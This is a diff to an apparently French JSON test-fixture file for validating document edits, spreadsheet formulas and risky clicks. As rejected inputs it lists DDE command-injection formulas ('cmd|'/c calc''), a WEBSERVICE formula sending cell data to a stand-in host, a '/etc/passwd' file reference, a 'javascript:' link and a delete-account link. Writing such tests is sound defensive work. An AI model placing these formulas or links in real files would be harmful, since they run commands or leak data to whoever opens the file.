@@ -2,15 +2,18 @@
   "document": {
     "lignes": [{"n": 1, "style": "normal", "texte": "Reprise de forge"}, {"n": 2, "style": "normal", "texte": "Préparer"}, {"n": 3, "style": "normal", "texte": "Rôle : forge"}, {"n": 4, "style": "normal", "texte": "Durée : 2 h"}, {"n": 5, "style": "titre1", "texte": "Contrôler"}, {"n": 6, "style": "normal", "texte": ""}],
     "cas": [
-      ["style posé, paragraphe vide et style déjà en place laissés", {"actions": [{"type": "style", "de": 1, "a": 1, "style": "titre"}, {"type": "style", "de": 5, "a": 6, "style": "titre1"}]}, ["style"], 0],
-      ["hors du document, style inconnu, plage à l'envers", {"actions": [{"type": "style", "de": 1, "a": 9, "style": "titre"}, {"type": "style", "de": 1, "a": 1, "style": "constructor"}, {"type": "style", "de": 3, "a": 2, "style": "puces"}, {"type": "remplacer", "n": 0, "texte": "x"}]}, [], 4],
+      ["style posé, paragraphe vide et style déjà en place laissés", {"actions": [{"type": "style", "n": [1], "style": "titre"}, {"type": "style", "n": [5, 6], "style": "titre1"}]}, ["style"], 0],
+      ["hors du document, style inconnu, plage à l'envers", {"actions": [{"type": "style", "n": [1, 2, 3, 4, 5, 6, 7, 8, 9], "style": "titre"}, {"type": "style", "n": [1], "style": "constructor"}, {"type": "style", "n": 3, "style": "puces"}, {"type": "remplacer", "n": 0, "texte": "x"}]}, [], 4],
       ["action hors de la liste", {"actions": [{"type": "macro", "code": "x"}, {"type": "constructor", "n": 1}, "supprimer", null]}, [], 2],
-      ["tableau : ses paragraphes ne servent plus à autre chose", {"actions": [{"type": "style", "de": 3, "a": 4, "style": "puces"}, {"type": "tableau", "de": 3, "a": 4, "lignes": [["Champ", "Valeur"], ["Rôle", "forge"], ["Durée"]]}, {"type": "supprimer", "n": 4}]}, ["tableau"], 1],
+      ["tableau : ses paragraphes ne servent plus à autre chose", {"actions": [{"type": "style", "n": [3, 4], "style": "puces"}, {"type": "tableau", "de": 3, "a": 4, "lignes": [["Champ", "Valeur"], ["Rôle", "forge"], ["Durée"]]}, {"type": "supprimer", "n": 4}]}, ["tableau"], 1],
       ["texte identique : rien ; deux remplacements : le premier", {"actions": [{"type": "remplacer", "n": 2, "texte": "Préparer"}, {"type": "remplacer", "n": 1, "texte": "Reprise\nde la forge"}, {"type": "remplacer", "n": 1, "texte": "autre"}]}, ["remplacer"], 1],
       ["accent : extrait présent seulement", {"actions": [{"type": "accent", "n": 4, "extrait": "2 h", "effet": "gras"}, {"type": "accent", "n": 4, "extrait": "3 h", "effet": "gras"}]}, ["accent"], 1],
-      ["insertion au début et nouveau tableau", {"actions": [{"type": "inserer", "apres": 0, "texte": "Avant", "style": "normal"}, {"type": "inserer_tableau", "apres": 6, "lignes": [["a", "b"]]}, {"type": "inserer", "apres": 7, "texte": "x", "style": "normal"}]}, ["inserer", "inserer_tableau"], 1],
+      ["insertion au début et nouveau tableau", {"actions": [{"type": "inserer", "apres": 0, "texte": "Avant", "style": "normal"}, {"type": "inserer_tableau", "apres": 6, "lignes": [["a", "b"]]}, {"type": "inserer", "apres": 9, "texte": "x", "style": "normal"}]}, ["inserer", "inserer_tableau"], 1],
       ["supprimé une fois, plus touché ensuite", {"actions": [{"type": "accent", "n": 2, "extrait": "Prép", "effet": "gras"}, {"type": "supprimer", "n": 2}, {"type": "supprimer", "n": 2}]}, ["supprimer"], 2],
-      ["pas de liste d'actions", {"actions": "supprimer tout"}, [], 0]
+      ["repère recopié : retiré ; plusieurs paragraphes dans un ajout : séparés", {"actions": [{"type": "remplacer", "n": 2, "texte": "[2|normal] Préparer"}, {"type": "inserer", "apres": 6, "texte": "[7|titre1] Contact\n[8|normal] Écrire.", "style": "normal"}]}, ["inserer", "inserer"], 0],
+    ["ajouts à la suite, en fin de document", {"actions": [{"type": "inserer", "apres": 6, "texte": "Contact", "style": "titre1"}, {"type": "inserer", "apres": 7, "texte": "Écrire.", "style": "normal"}, {"type": "inserer", "apres": 9, "texte": "Fin", "style": "normal"}]}, ["inserer", "inserer"], 1],
+    ["deux styles pour un paragraphe : le dernier compte", {"actions": [{"type": "style", "n": [1, 2, 3], "style": "titre1"}, {"type": "style", "n": [2, 3], "style": "normal"}, {"type": "style", "n": [4], "style": "puces"}, {"type": "style", "n": [4], "style": "normal"}]}, ["style"], 0],
+    ["pas de liste d'actions", {"actions": "supprimer tout"}, [], 0]
     ]
   },
   "cellules": [
@@ -19,6 +22,7 @@
     ["C2", "C2", "=WEBSERVICE(\"http://a/\"&A1)", false], ["C2", "C2", "=IF(1;hyperlink (\"x\"))", false], ["C2", "C2", "=cmd|'/c calc'!A0", false], ["C2", "C2", "+cmd|'/c calc'!A0", false], ["C2", "C2", "@SUM(1)|x", false],
     ["C2", "C2", "='[Paie.xlsx]Feuil1'!A1", false], ["C2", "C2", "='file:///etc/passwd'#$x.A1", false], ["C2", "C2", "=IF(A1=\"a|b\",1,2)", true], ["C2", "C2", "=SUM(Ventes[Total])", true]
   ],
+  "formules": [["=SI(B2<10,\"SI(x)\",somme.si(A:A,\">1\"))", "=IF(B2<10,\"SI(x)\",SUMIF(A:A,\">1\"))"], ["=SUM(A1:A3)", "=SUM(A1:A3)"], ["SI(oui)", "SI(oui)"]],
   "clics": [
     [{"genre": "lien", "nom": "Documentation", "href": "https://a.lan/docs"}, false], [{"genre": "lien", "nom": "Suite", "href": "https://a.lan/compte/delete?id=4"}, true], [{"genre": "lien", "nom": "Se déconnecter", "href": "https://a.lan/x"}, true],
     [{"genre": "lien", "nom": "Suite", "href": "javascript:alert(1)"}, true], [{"genre": "bouton", "nom": "Suite", "anodin": false}, true], [{"genre": "bouton", "nom": "Plus de détails", "anodin": true}, false], [{"genre": "bouton", "nom": "Tout supprimer", "anodin": true}, true],
